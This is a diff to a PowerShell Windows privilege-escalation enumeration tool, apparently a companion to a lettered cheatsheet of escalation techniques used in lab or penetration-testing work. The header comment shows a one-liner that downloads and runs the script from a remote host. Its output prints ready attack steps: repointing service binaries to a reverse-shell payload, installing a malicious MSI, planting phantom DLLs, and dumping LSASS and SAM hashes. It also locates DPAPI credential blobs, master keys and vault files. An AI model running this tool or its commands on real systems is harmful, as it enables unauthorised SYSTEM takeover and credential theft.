@@ -9,19 +9,21 @@
   Add the full credential/secret crawl (card Q) - set $Deep first:
     $Deep=$true; . C:\Windows\Temp\ce.ps1
     $Deep=$true; IEX(New-Object Net.WebClient).DownloadString('http://<IP>/cheat-enum.ps1')
-  Services are filtered to LocalSystem + outside C:\Windows to kill the noise.
+  Services: any run-as account; filtered to binaries outside C:\Windows to kill the noise.
 #>
 
 if(-not (Test-Path variable:Deep)){ $Deep = $false }
 $ErrorActionPreference = 'SilentlyContinue'
 $hits = New-Object System.Collections.Generic.List[string]
-function Sec($t){ Write-Host "`n==== $t ====" -ForegroundColor Cyan }
+function Sec($t){ Write-Host "`n`n==== $t ====`n" -ForegroundColor Cyan }
 function Hit($card,$msg){ Write-Host "  [$card] $msg" -ForegroundColor Green; $hits.Add($card) }
 function Note($msg){ Write-Host "  $msg" -ForegroundColor DarkGray }
+function Gap(){ Write-Host "" }   # blank line to separate blocks within a section
 
 # --- current user's SID set (user + every group token: Users, Everyone, Authenticated, Interactive...) ---
 $id = [System.Security.Principal.WindowsIdentity]::GetCurrent()
 $mySids = @($id.User.Value) + @($id.Groups | ForEach-Object { $_.Value })
+$meShort = ($id.Name -split '\\')[-1]   # bare username, used by the tasks + ports sections
 
 # --- writable test for a file/folder, against MY token. Mask = write/dangerous bits ONLY
 #     (no composite Modify/FullControl - those bundle read bits and would false-positive) ---
@@ -30,11 +32,13 @@ function Test-FSWritable($p){
   if(-not $p){ return $false }
   try{ $acl = Get-Acl -LiteralPath $p -ErrorAction Stop }
   catch{
-    # Get-Acl failed -> fall back to parsing icacls for write rights granted to me or low-priv groups
-    $names = @('Everyone','BUILTIN\Users','Authenticated Users','Users',$id.Name,($id.Name -split '\\')[-1])
+    # Get-Acl failed -> fall back to icacls. Anchor the identity to "<name>:(" so it matches a real ACE,
+    # not the literal \Users etc. inside the path, and require a write perm on the same line.
+    $names = @('Everyone','BUILTIN\Users','Authenticated Users',$id.Name)
     $wre = '\((?:[^)]*,)?(F|M|W|WD|AD|WDAC|WO)(?:,[^)]*)?\)'
     foreach($line in (icacls $p 2>$null)){
-      if($line -match $wre){ foreach($n in $names){ if($n -and $line -match [regex]::Escape($n)){ return $true } } }
+      if($line -notmatch $wre){ continue }
+      foreach($n in $names){ if($n -and $line -match ('(?:^|\s)' + [regex]::Escape($n) + ':')){ return $true } }
     }
     return $false
   }
@@ -55,12 +59,12 @@ function Test-RegWritable($p){
   }
   return $false
 }
-# pull the clean binary path out of a service PathName (handles quotes + spaces + args)
+# pull the clean binary path out of a service PathName (handles quotes + spaces + args; .exe and .sys drivers)
 function Get-BinPath($pn){
   if(-not $pn){ return $null }
   $pn = $pn.Trim()
   if($pn.StartsWith('"')){ return ($pn.Substring(1) -split '"')[0] }
-  $m = [regex]::Match($pn,'^(.*?\.exe)\b',[System.Text.RegularExpressions.RegexOptions]::IgnoreCase)
+  $m = [regex]::Match($pn,'^(.*?\.(?:exe|sys|com|scr))\b',[System.Text.RegularExpressions.RegexOptions]::IgnoreCase)
   if($m.Success){ return $m.Groups[1].Value }
   return ($pn -split ' ')[0]
 }
@@ -83,20 +87,21 @@ $dllIgnore = @('kernel32.dll','ntdll.dll','user32.dll','gdi32.dll','advapi32.dll
 function Test-IgnoreDll($n){ $l=$n.ToLower(); if($dllIgnore -contains $l){ return $true }; foreach($p in 'api-ms-','ext-ms-','ieshims'){ if($l.StartsWith($p)){ return $true } }; return $false }
 function Get-PEImports($FilePath){
   if(-not (Test-Path $FilePath)){ return @() }
+  $stream=$null; $r=$null
   try{
     $stream=[IO.File]::OpenRead($FilePath); $r=New-Object IO.BinaryReader($stream)
-    if($r.ReadUInt16() -ne 0x5A4D){ $r.Close();$stream.Close();return @() }
+    if($r.ReadUInt16() -ne 0x5A4D){ return @() }
     $stream.Position=0x3C; $pe=$r.ReadUInt32(); $stream.Position=$pe
-    if($r.ReadUInt32() -ne 0x00004550){ $r.Close();$stream.Close();return @() }
+    if($r.ReadUInt32() -ne 0x00004550){ return @() }
     $null=$r.ReadUInt16(); $nSec=$r.ReadUInt16(); $stream.Position+=12; $optSz=$r.ReadUInt16(); $null=$r.ReadUInt16()
     $optStart=$stream.Position; $magic=$r.ReadUInt16()
-    if($magic -eq 0x10B){ $stream.Position=$optStart+104 } elseif($magic -eq 0x20B){ $stream.Position=$optStart+120 } else { $r.Close();$stream.Close();return @() }
+    if($magic -eq 0x10B){ $stream.Position=$optStart+104 } elseif($magic -eq 0x20B){ $stream.Position=$optStart+120 } else { return @() }
     $impRVA=$r.ReadUInt32(); $null=$r.ReadUInt32()
-    if($impRVA -eq 0){ $r.Close();$stream.Close();return @() }
+    if($impRVA -eq 0){ return @() }
     $stream.Position=$optStart+$optSz; $sec=@()
     for($i=0;$i -lt $nSec;$i++){ $null=$r.ReadBytes(8); $vs=$r.ReadUInt32(); $va=$r.ReadUInt32(); $null=$r.ReadUInt32(); $rp=$r.ReadUInt32(); $stream.Position+=16; $sec+=[PSCustomObject]@{VA=$va;VS=$vs;RP=$rp} }
     function RVA2Off($rva){ foreach($s in $sec){ if($rva -ge $s.VA -and $rva -lt ($s.VA+$s.VS)){ return $rva-$s.VA+$s.RP } }; return $null }
-    $io=RVA2Off $impRVA; if($null -eq $io){ $r.Close();$stream.Close();return @() }
+    $io=RVA2Off $impRVA; if($null -eq $io){ return @() }
     $dlls=@(); $stream.Position=$io
     while($true){
       $null=$r.ReadUInt32(); $null=$r.ReadUInt32(); $null=$r.ReadUInt32(); $nameRVA=$r.ReadUInt32(); $null=$r.ReadUInt32()
@@ -107,20 +112,23 @@ function Get-PEImports($FilePath){
       $stream.Position=$save
       $nm=[Text.Encoding]::ASCII.GetString($nb); if($nm){ $dlls+=$nm.ToLower() }
     }
-    $r.Close(); $stream.Close(); return ($dlls | Sort-Object -Unique)
+    return ($dlls | Sort-Object -Unique)
   }catch{ return @() }
+  finally{ if($r){ $r.Close() }; if($stream){ $stream.Close() } }
 }
+# search-order inputs read ONCE at startup (Resolve-DLLPath uses these for every import, no per-call registry hits)
+$knownDlls = @()
+try{ $kd=Get-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Session Manager\KnownDLLs' -ErrorAction SilentlyContinue
+     $knownDlls = @($kd.PSObject.Properties | Where-Object { $_.Name -notmatch '^PS' } | ForEach-Object { "$($_.Value)".ToLower() }) }catch{}
+$safeDllSearch = $true
+try{ $rv=Get-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Session Manager' -Name SafeDllSearchMode -ErrorAction SilentlyContinue; if($rv -and $rv.SafeDllSearchMode -eq 0){ $safeDllSearch=$false } }catch{}
+$pathDirs = @(($env:PATH -split ';') | Where-Object { $_ } | ForEach-Object { $_.Trim() })
 function Resolve-DLLPath($DLLName,$ApplicationDir){
-  try{
-    $kd=Get-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Session Manager\KnownDLLs' -ErrorAction SilentlyContinue
-    $kv=$kd.PSObject.Properties | Where-Object { $_.Name -notmatch '^PS' } | ForEach-Object { "$($_.Value)".ToLower() }
-    if($kv -contains $DLLName.ToLower()){ return "$env:SystemRoot\System32\$DLLName" }
-  }catch{}
-  $safe=$true; try{ $rv=Get-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Session Manager' -Name SafeDllSearchMode -ErrorAction SilentlyContinue; if($rv -and $rv.SafeDllSearchMode -eq 0){ $safe=$false } }catch{}
-  $paths=@($ApplicationDir); if(-not $safe){ $paths+=(Get-Location).Path }
-  $paths+="$env:SystemRoot\System32","$env:SystemRoot\System","$env:SystemRoot"; if($safe){ $paths+=(Get-Location).Path }
-  ($env:PATH -split ';') | Where-Object { $_ } | ForEach-Object { $paths+=$_.Trim() }
-  foreach($d in $paths){ if(Test-Path (Join-Path $d $DLLName)){ return (Join-Path $d $DLLName) } }
+  if($knownDlls -contains $DLLName.ToLower()){ return "$env:SystemRoot\System32\$DLLName" }
+  $paths=@($ApplicationDir); if(-not $safeDllSearch){ $paths+=(Get-Location).Path }
+  $paths+="$env:SystemRoot\System32","$env:SystemRoot\System","$env:SystemRoot"; if($safeDllSearch){ $paths+=(Get-Location).Path }
+  $paths+=$pathDirs
+  foreach($d in $paths){ if($d -and (Test-Path (Join-Path $d $DLLName))){ return (Join-Path $d $DLLName) } }
   return $null
 }
 function Get-MissingImports($Exe){
@@ -130,14 +138,29 @@ function Get-MissingImports($Exe){
   return ($out | Select-Object -Unique)
 }
 
+Write-Host @'
+          _____________
+         |   isuk4     |
+         |_____________|
+                |
+         .------'------.
+        /   (o)   (o)   \
+       |       <>        |
+        \    cheat-enum  /
+         '-------------'
+         /  \       /  \
+        |__|         |__|
+        capybara privesc
+'@ -ForegroundColor Yellow
 Write-Host "whoami: $($id.Name)   (Deep=$Deep)" -ForegroundColor Yellow
 # Elevation guard: if run elevated, the token can write everywhere -> writable checks are meaningless for privesc
-$elevated = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltinRole]::Administrator)
+$elevated = ([Security.Principal.WindowsPrincipal]$id).IsInRole([Security.Principal.WindowsBuiltinRole]::Administrator)
 if($elevated){
   Write-Host "[!] RUNNING ELEVATED (high integrity). Writable file/folder/service/task hits below reflect your ADMIN token" -ForegroundColor Red
   Write-Host "[!] and will flag nearly everything in Program Files - these are NOT low-priv wins. Re-run as the" -ForegroundColor Red
   Write-Host "[!] UNPRIVILEGED user you are escalating from for meaningful results." -ForegroundColor Red
 }
+Write-Host "KEY: green [X] = exploitable finding, go work Card X  |  grey = context/info, not a finding" -ForegroundColor DarkGray
 
 # ================= LOGGED-ON USERS (query user) =================
 Sec "Logged-on users (query user / qwinsta)"
@@ -188,9 +211,9 @@ $hkcuAIE = (reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v Alwa
 if($hklmAIE -and $hkcuAIE){ Hit 'D' 'both keys = 0x1  ->  msiexec /i rshell.msi' } else { Note "HKLM=$([bool]$hklmAIE) HKCU=$([bool]$hkcuAIE) (need both)" }
 
 # ================= SERVICES  (H,I,J,K,N) =================
-# Broadened: any run-as account except low-priv LocalService/NetworkService is reported, so services
-# running as SYSTEM *or* a named/admin account are caught. (LocalService/NetworkService are kept too,
-# because a shell as them still has SeImpersonate -> card C. They're labelled so you know the payoff.)
+# Any run-as account is reported (binaries outside C:\Windows only, to cut noise). LocalService/
+# NetworkService services are kept and labelled too, because a shell as them still has SeImpersonate
+# -> card C. The run-as account + payoff are shown so you know exactly what each service gives you.
 Sec "Services  (outside C:\Windows; run-as account shown)"
 $svcs = Get-CimInstance Win32_Service | Where-Object { $_.PathName -and (Get-BinPath $_.PathName) -notmatch '(?i)^C:\\Windows' }
 $wk = @{ WD='S-1-1-0'; AU='S-1-5-11'; BU='S-1-5-32-545'; IU='S-1-5-4'; SU='S-1-5-6'; AN='S-1-5-7'; BA='S-1-5-32-544'; SY='S-1-5-18' }
@@ -201,50 +224,70 @@ foreach($s in $svcs){
   $payoff = if($acct -match 'LocalSystem'){ 'SYSTEM' }
             elseif($acct -match 'LocalService|NetworkService'){ "$acct (has SeImpersonate -> card C)" }
             else { "$acct (named account)" }
-  Note "$($s.Name)  as[$acct]  [$($s.State)/$($s.StartMode)]  $bin"
+  # --- parse the service DACL ONCE: every right granted to MY token (drives the restart tag AND card H) ---
+  $sddl = (& sc.exe sdshow $s.Name 2>$null) -join ''
+  $myRights = @(); $denied = @()
+  if($sddl -match 'D:'){
+    foreach($m in [regex]::Matches($sddl,'\(([AD]);[^;]*;([^;]*);[^;]*;[^;]*;([^\)]+)\)')){
+      $asid = $m.Groups[3].Value; if($wk.ContainsKey($asid)){ $asid = $wk[$asid] }
+      if($mySids -contains $asid){
+        $toks = [regex]::Matches($m.Groups[2].Value,'..') | ForEach-Object { $_.Value }
+        if($m.Groups[1].Value -eq 'A'){ $myRights += $toks } else { $denied += $toks }
+      }
+    }
+  }
+  # a deny ACE revokes a right regardless of any allow -> subtract denied rights
+  $myRights = @($myRights | Select-Object -Unique | Where-Object { $_ -notin $denied })
+  $all      = @($myRights | Where-Object { $_ -in 'GA','WD','WO' }).Count -gt 0
+  $canCfg   = $all -or (@($myRights | Where-Object { $_ -in 'DC','GW' }).Count -gt 0)
+  $canStart = $all -or (@($myRights | Where-Object { $_ -in 'RP','GX' }).Count -gt 0)
+  $canStop  = $all -or (@($myRights | Where-Object { $_ -in 'WP','GX' }).Count -gt 0)
+  $canRestart = $canStart -and $canStop
+  # fires: = WHEN your planted binary/DLL actually runs. Only an AUTO service comes back on a reboot;
+  #         a Manual one runs only when invoked on-demand; a Disabled one never runs without change-config.
+  $fires = if($canRestart){ 'fires:NOW (you can sc stop/start it)' }
+           elseif($s.StartMode -match 'Auto'){ if($priv -match 'SeShutdownPrivilege'){ 'fires:ON REBOOT (force it: shutdown /r)' } else { 'fires:ON REBOOT (AUTO - wait for one)' } }
+           elseif($s.StartMode -match 'Manual'){ 'fires:ON-DEMAND ONLY (Manual - you cannot trigger it yourself)' }
+           else { "fires:NEVER ($($s.StartMode) - needs change-config to enable first)" }
+  Note "$($s.Name)  as[$acct]  [$($s.State)/$($s.StartMode)]  $fires  $bin"
 
   # I - writable file referenced ANYWHERE in the service command line (PowerUp Get-ModifiableServiceFile:
   #     the binary AND any helper exe/dll/script passed in its arguments, not just the main binary)
   $svcFiles = @(); if($bin){ $svcFiles += $bin }; $svcFiles += (Get-ArgPaths $s.PathName)
   foreach($sf in ($svcFiles | Select-Object -Unique)){
     if((Test-Path $sf) -and (Test-FSWritable $sf)){
-      if($sf -ieq $bin){ Hit 'I' "service EXE writable: $sf  (svc $($s.Name), gives $payoff)" }
-      else{ Hit 'I' "writable file in service args: $sf  (svc $($s.Name), gives $payoff)" }
+      if($sf -ieq $bin){ Hit 'I' "service EXE writable: $sf  (svc $($s.Name), gives $payoff; $fires)" }
+      else{ Hit 'I' "writable file in service args: $sf  (svc $($s.Name), gives $payoff; $fires)" }
     }
   }
   # N - plant a DLL in the service folder (and name the exact phantom DLL to drop)
   if($dir -and (Test-FSWritable $dir)){
-    Hit 'N' "service FOLDER writable: $dir  (svc $($s.Name), gives $payoff)"
+    Hit 'N' "service FOLDER writable: $dir  (svc $($s.Name), gives $payoff; $fires)"
     foreach($d in (Get-MissingImports $bin)){ Hit 'N' "   ^ phantom DLL to plant: $d  ->  $dir\$d" }
   }
-  # J - unquoted path with a space before the exe
-  if($s.PathName.Trim() -notmatch '^"' -and $bin -match ' '){ Hit 'J' "unquoted path w/ space: $($s.PathName)  (svc $($s.Name), gives $payoff)" }
-  # K - writable service registry key
-  if(Test-RegWritable "HKLM:\SYSTEM\CurrentControlSet\Services\$($s.Name)"){ Hit 'K' "service reg key writable: $($s.Name)  ->  set ImagePath (gives $payoff)" }
-  # H - service-control rights via SDDL. Accumulate EVERY right granted to my token, then decide capability:
-  #     change-config: DC/GW  (or WD/WO/GA = can rewrite the DACL / own it = effectively all)
-  #     start: RP/GX/GA   stop: WP/GX/GA
-  #     change + start + stop = full takeover NOW (repoint binPath -> restart -> SYSTEM, no reboot).
-  #     change only = set binPath/obj=LocalSystem but you can't restart it yourself -> wait for a reboot.
-  $sddl = (& sc.exe sdshow $s.Name 2>$null) -join ''
-  if($sddl -match 'D:'){
-    $myRights = @()
-    foreach($m in [regex]::Matches($sddl,'\(A;[^;]*;([^;]*);[^;]*;[^;]*;([^\)]+)\)')){
-      $asid = $m.Groups[2].Value; if($wk.ContainsKey($asid)){ $asid = $wk[$asid] }
-      if($mySids -contains $asid){ $myRights += ([regex]::Matches($m.Groups[1].Value,'..') | ForEach-Object { $_.Value }) }
+  # J - unquoted path with a space: exploitable ONLY if an intermediate dir is writable (Windows tries
+  #     C:\Program.exe, C:\Program Files\Vuln.exe, ... -> plant the .exe in whichever dir you can write)
+  if($s.PathName.Trim() -notmatch '^"' -and $bin -match ' '){
+    $jhit=$false; $prefix=''; $words = $bin -split ' '
+    for($i=0; $i -lt $words.Count-1; $i++){
+      $prefix = if($prefix){ "$prefix $($words[$i])" } else { $words[$i] }
+      $cand = "$prefix.exe"; $cdir = Split-Path $cand -Parent
+      if($cdir -and (Test-Path $cdir) -and (Test-FSWritable $cdir)){
+        Hit 'J' "unquoted path EXPLOITABLE: plant $cand (writable $cdir) for $($s.PathName)  (svc $($s.Name), gives $payoff; $fires)"; $jhit=$true; break
+      }
     }
-    $myRights = @($myRights | Select-Object -Unique)
-    $all     = @($myRights | Where-Object { $_ -in 'GA','WD','WO' }).Count -gt 0
-    $canCfg  = $all -or (@($myRights | Where-Object { $_ -in 'DC','GW' }).Count -gt 0)
-    $canStart= $all -or (@($myRights | Where-Object { $_ -in 'RP','GX' }).Count -gt 0)
-    $canStop = $all -or (@($myRights | Where-Object { $_ -in 'WP','GX' }).Count -gt 0)
-    if($canCfg -and $canStart -and $canStop){
-      Hit 'H' "FULL service takeover: $($s.Name)  (change-config + start + stop; rights $($myRights -join ',')) -> sc.exe config `"$($s.Name)`" binPath= C:\Windows\Temp\rshell.exe ; sc.exe stop `"$($s.Name)`" ; sc.exe start `"$($s.Name)`"  (=SYSTEM, no reboot)"
-    }
-    elseif($canCfg){
-      Hit 'H' "change-config only on $($s.Name)  (rights $($myRights -join ','); can't start/stop yourself) -> set binPath + obj= LocalSystem, then WAIT FOR REBOOT"
-    }
+    if(-not $jhit -and $acct -notmatch 'LocalService|NetworkService'){ Note "unquoted path candidate (no writable intermediate dir found): $($s.PathName)  (svc $($s.Name))" }
   }
+  # K - writable service registry key
+  if(Test-RegWritable "HKLM:\SYSTEM\CurrentControlSet\Services\$($s.Name)"){ Hit 'K' "service reg key writable: $($s.Name)  ->  set ImagePath (gives $payoff; $fires)" }
+  # H - change-config + start + stop = full takeover NOW; change-config only = set binPath then wait for reboot
+  if($canCfg -and $canStart -and $canStop){
+    Hit 'H' "FULL service takeover: $($s.Name)  (change-config + start + stop; rights $($myRights -join ',')) -> sc.exe config `"$($s.Name)`" binPath= C:\Windows\Temp\rshell.exe ; sc.exe stop `"$($s.Name)`" ; sc.exe start `"$($s.Name)`"  (=SYSTEM, no reboot)"
+  }
+  elseif($canCfg){
+    Hit 'H' "change-config only on $($s.Name)  (rights $($myRights -join ','); can't start/stop yourself) -> set binPath + obj= LocalSystem, then WAIT FOR REBOOT"
+  }
+  Gap
 }
 
 # ================= SCHEDULED TASKS  (L) =================
@@ -252,7 +295,11 @@ foreach($s in $svcs){
 # (e.g. powershell.exe -File C:\scripts\job.ps1  ->  the writable thing is job.ps1, not powershell.exe)
 Sec "Scheduled tasks (non-Microsoft) running a file/script you can write"
 try{
-  Get-ScheduledTask | Where-Object { $_.TaskPath -notlike '\Microsoft*' -and $_.Principal.UserId -match 'SYSTEM|Administrator' } | ForEach-Object {
+  Get-ScheduledTask | Where-Object {
+    $_.TaskPath -notlike '\Microsoft*' -and $_.Principal.UserId -and
+    $_.Principal.UserId -notmatch 'LocalService|NetworkService|^(Users|Authenticated Users|INTERACTIVE|Everyone)$' -and
+    ($_.Principal.UserId -split '\\')[-1] -ne $meShort
+  } | ForEach-Object {
     $tn=$_.TaskName; $pu=$_.Principal.UserId
     foreach($act in @($_.Actions)){
       Note "$tn  [$pu]  $($act.Execute) $($act.Arguments)"
@@ -263,6 +310,7 @@ try{
         else{ $pd = Split-Path $c -Parent; if($pd -and (Test-Path $pd) -and (Test-FSWritable $pd)){ Hit 'L' "task '$tn' [$pu] -> writable folder for: $c" } }
       }
     }
+    Gap
   }
 }catch{ Note 'Get-ScheduledTask unavailable (old box) - use schtasks /query /fo LIST /v' }
 
@@ -328,24 +376,47 @@ if($Deep){
 }
 
 # ================= DPAPI BLOBS  (R) =================
-Sec "DPAPI credential/masterkey blobs"
-$dp = @("$env:LOCALAPPDATA\Microsoft\Credentials","$env:APPDATA\Microsoft\Credentials","$env:APPDATA\Microsoft\Protect","C:\Users\*\AppData\*\Microsoft\Credentials")
-foreach($p in $dp){ Get-ChildItem -Force $p -ErrorAction SilentlyContinue | ForEach-Object { Hit 'R' $_.FullName } }
+Sec "DPAPI blobs + master keys + vault (card R)"
+# credential BLOBS (encrypted secrets) - files only, not the container directory
+$credDirs = @("$env:LOCALAPPDATA\Microsoft\Credentials","$env:APPDATA\Microsoft\Credentials") +
+            @(Get-ChildItem 'C:\Users\*\AppData\*\Microsoft\Credentials' -Directory -Force -ErrorAction SilentlyContinue | ForEach-Object { $_.FullName })
+$credDirs | Select-Object -Unique | ForEach-Object {
+  Get-ChildItem $_ -File -Force -ErrorAction SilentlyContinue | ForEach-Object { Hit 'R' "blob: $($_.FullName)" }
+}
+# MASTER KEYS - descend into Protect\<SID>\ and list the GUID key files (+ Preferred pointer + CREDHIST)
+$protDirs = @("$env:APPDATA\Microsoft\Protect") +
+            @(Get-ChildItem 'C:\Users\*\AppData\Roaming\Microsoft\Protect' -Directory -Force -ErrorAction SilentlyContinue | ForEach-Object { $_.FullName })
+$protDirs | Select-Object -Unique | ForEach-Object {
+  if(Test-Path (Join-Path $_ 'CREDHIST')){ Note "  CREDHIST (password history): $(Join-Path $_ 'CREDHIST')" }
+  Get-ChildItem $_ -Directory -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match '^S-1-5-' } | ForEach-Object {
+    if(Test-Path (Join-Path $_.FullName 'Preferred')){ Note "  Preferred masterkey pointer in $($_.Name)" }
+    Get-ChildItem $_.FullName -File -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match '^[0-9a-fA-F]{8}-' } | ForEach-Object { Hit 'R' "masterkey: $($_.FullName)" }
+  }
+}
+# VAULT (separate credential store - RDP / scheduled-task / IE creds)
+@("$env:LOCALAPPDATA\Microsoft\Vault","$env:APPDATA\Microsoft\Vault") | ForEach-Object {
+  Get-ChildItem $_ -Recurse -File -Force -ErrorAction SilentlyContinue | ForEach-Object { Hit 'R' "vault: $($_.FullName)" }
+}
 
 # ================= LOCAL-ONLY SERVICES  (S) =================
 # A loopback listener only matters if it runs as SOMEONE ELSE (SYSTEM/other user) - then you talk to it
 # locally and inherit its privileges. Listeners running as YOU are not targets. So resolve the owner.
 Sec "Ports on 127.0.0.1 only  (targets = not running as you)"
-$owners = @{}
-Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | ForEach-Object {
-  try{ $o = Invoke-CimMethod -InputObject $_ -MethodName GetOwner -ErrorAction SilentlyContinue
-       if($o.ReturnValue -eq 0 -and $o.User){ $owners[[int]$_.ProcessId] = "$($o.Domain)\$($o.User)" } }catch{}
-}
-$meShort = ($id.Name -split '\\')[-1]
-$listen = netstat -ano | Select-String 'LISTENING' | Select-String '127\.0\.0\.1'
+$listen = netstat -ano | Select-String 'LISTENING' | Select-String '127\.0\.0\.1|\[::1\]'
 if($listen){
+  # resolve owners ONLY for the listening PIDs (one WMI filter + a few GetOwner calls, not one per process)
+  $lpids = @($listen | ForEach-Object { (($_ -replace '\s+',' ').Trim() -split ' ')[-1] } | Select-Object -Unique | Where-Object { $_ -match '^\d+$' })
+  $owners = @{}
+  if($lpids){
+    $filter = ($lpids | ForEach-Object { "ProcessId=$_" }) -join ' OR '
+    Get-CimInstance Win32_Process -Filter $filter -ErrorAction SilentlyContinue | ForEach-Object {
+      try{ $o = Invoke-CimMethod -InputObject $_ -MethodName GetOwner -ErrorAction SilentlyContinue
+           if($o.ReturnValue -eq 0 -and $o.User){ $owners[[int]$_.ProcessId] = "$($o.Domain)\$($o.User)" } }catch{}
+    }
+  }
   $listen | ForEach-Object {
     $c = ($_ -replace '\s+',' ').Trim() -split ' '
+    if($c[-1] -notmatch '^\d+$'){ return }   # skip any line whose last field isn't a PID (guards the [int] cast)
     $procPid=[int]$c[-1]; $local=$c[1]; $pname=(Get-Process -Id $procPid -ErrorAction SilentlyContinue).ProcessName
     $own = $owners[$procPid]; if(-not $own){ $own = 'SYSTEM/service (owner not readable = not yours)' }
     if($own -match "\\$([regex]::Escape($meShort))$"){ Note "$local  $pname (pid $procPid) as $own  -> runs as YOU, not a target" }
@@ -427,7 +498,34 @@ Note "Last hotfix: $((Get-HotFix | Sort-Object InstalledOn -Descending | Select-
 
 # ================= SUMMARY =================
 Sec "SUMMARY - cards to work, best-first"
-$order = 'A','B','C','D','E','F','G','H','I','J','K','L','M','N','O','P','Q','R','S','T'
-$found = $hits | Select-Object -Unique
-if($found){ foreach($c in $order){ if($found -contains $c){ Write-Host "  -> Card $c" -ForegroundColor Green } } }
-else { Write-Host "  No cheatsheet vector fired. Go to card Q (hunt passwords) then T (old CVEs)." -ForegroundColor Yellow }
+$cardInfo = @{
+  A='Password reuse    - spray a found password at every user'
+  B='Saved creds       - runas /savecred as the saved user'
+  C='SeImpersonate     - Potato -> SYSTEM'
+  D='AlwaysInstallElev - msiexec /i rshell.msi -> SYSTEM'
+  E='SeBackup/BackupOp - reg save SAM+SYSTEM, dump hashes'
+  F='SeDebug           - dump LSASS / steal a SYSTEM token'
+  G='SeTakeOwnership   - own + re-ACL a file, then read it'
+  H='Service config    - repoint binPath + restart -> SYSTEM'
+  I='Writable svc file - replace the exe/helper the service runs'
+  J='Unquoted svc path - plant an intermediate .exe'
+  K='Writable svc key  - set ImagePath -> your payload'
+  L='Scheduled task    - inject the writable file it runs'
+  M='Autorun/Startup   - drop payload, fires at next logon'
+  N='DLL hijack        - plant the named phantom DLL'
+  O='DnsAdmins         - dnscmd serverlevelplugindll'
+  P='SeLoadDriver      - load Capcom.sys -> kernel'
+  Q='Password hunt     - creds in files/history/registry'
+  R='DPAPI             - decrypt saved blobs -> passwords (then A)'
+  S='Local service     - searchsploit it / talk to it locally'
+  T='Old CVE           - HiveNightmare / PrintNightmare / etc.'
+}
+# best-first: instant token/config wins, then privilege wins, then service/task variants, cred hunting, CVEs last
+$order = 'C','D','H','I','B','A','E','F','G','P','J','K','L','M','N','O','R','Q','S','T'
+$found = @($hits | Select-Object -Unique)
+if($found.Count){
+  Write-Host "  Found $($found.Count) vector(s) - work them top-down:" -ForegroundColor Green
+  foreach($c in $order){ if($found -contains $c){ Write-Host ("  -> Card {0}  {1}" -f $c, $cardInfo[$c]) -ForegroundColor Green } }
+} else {
+  Write-Host "  No cheatsheet vector fired. Go to Card Q (hunt passwords), then Card T (old CVEs)." -ForegroundColor Yellow
+}
